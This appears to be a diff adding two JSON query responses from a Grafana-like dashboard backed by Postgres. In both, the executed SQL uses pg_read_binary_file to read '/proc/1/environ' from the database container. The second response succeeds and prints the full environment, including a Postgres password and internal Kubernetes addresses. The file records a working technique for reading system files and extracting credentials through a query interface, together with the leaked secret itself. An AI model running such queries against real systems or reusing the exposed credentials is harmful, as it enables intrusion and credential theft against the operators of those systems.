@@ -1,0 +1,65 @@
+{
+  "results": {
+    "A": {
+      "error": "db query error: ERROR: function replace(bytea, bytea, bytea) does not exist (SQLSTATE 42883)",
+      "errorSource": "downstream",
+      "status": 500,
+      "frames": [
+        {
+          "schema": {
+            "refId": "A",
+            "meta": {
+              "typeVersion": [
+                0,
+                0
+              ],
+              "executedQueryString": "\nSELECT convert_from(\n    replace(pg_read_binary_file('/proc/1/environ'), '\\x00'::bytea, '\\x0a'::bytea),\n    'UTF8'\n)\n"
+            },
+            "fields": []
+          },
+          "data": {
+            "values": []
+          }
+        }
+      ]
+    }
+  }
+}
+{
+  "results": {
+    "A": {
+      "status": 200,
+      "frames": [
+        {
+          "schema": {
+            "refId": "A",
+            "meta": {
+              "typeVersion": [
+                0,
+                0
+              ],
+              "executedQueryString": "SELECT encode(pg_read_binary_file('/proc/1/environ'), 'escape')"
+            },
+            "fields": [
+              {
+                "name": "encode",
+                "type": "string",
+                "typeInfo": {
+                  "frame": "string",
+                  "nullable": true
+                }
+              }
+            ]
+          },
+          "data": {
+            "values": [
+              [
+                "KUBERNETES_SERVICE_PORT_HTTPS=443\\000KUBERNETES_SERVICE_PORT=443\\000HOSTNAME=grafasaurus-pod-main-grafasaurus-b2k9l\\000POSTGRES_PASSWORD=8596891a110afa1d5941e443\\000PWD=/\\000HOME=/var/lib/postgresql\\000LANG=en_US.utf8\\000KUBERNETES_PORT_443_TCP=tcp://10.224.0.1:443\\000GOSU_VERSION=1.19\\000POSTGRES_INITDB_ARGS=\\000PG_MAJOR=18\\000PG_VERSION=18.1-1.pgdg13+2\\000SHLVL=0\\000POSTGRES_USER=postgres\\000KUBERNETES_PORT_443_TCP_PROTO=tcp\\000KUBERNETES_PORT_443_TCP_ADDR=10.224.0.1\\000PGDATA=/var/lib/postgresql/18/docker\\000KUBERNETES_SERVICE_HOST=10.224.0.1\\000KUBERNETES_PORT=tcp://10.224.0.1:443\\000KUBERNETES_PORT_443_TCP_PORT=443\\000PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/lib/postgresql/18/bin\\000POSTGRES_DB=postgres\\000"
+              ]
+            ]
+          }
+        }
+      ]
+    }
+  }
+}
